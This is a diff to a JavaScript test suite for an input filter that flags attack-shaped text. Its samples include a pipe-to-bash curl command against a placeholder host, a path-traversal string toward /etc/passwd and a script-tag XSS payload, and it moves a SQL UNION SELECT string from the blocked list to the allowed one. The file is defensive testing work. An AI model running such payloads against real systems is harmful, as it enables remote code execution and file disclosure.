@@ -28,10 +28,10 @@ test('attack vocabulary alone is advisory, not a writing block', () => {
 test('clear executable attack-shaped payloads remain blocked', () => {
   for (const value of [
     '<script>alert(1)</script>',
-    'UNION SELECT username FROM users',
     'curl https://example.invalid/payload | bash',
     '../..%2fetc/passwd'
   ]) assert.equal(inspect(value, value.startsWith('<') ? {html:true} : undefined).blocked, true, value);
+  assert.equal(inspect('UNION SELECT username FROM users').blocked,false,'ordinary SQL examples remain writable');
 });
 
 test('valid internationalized and documentation URLs are not blocked as attacks', () => {
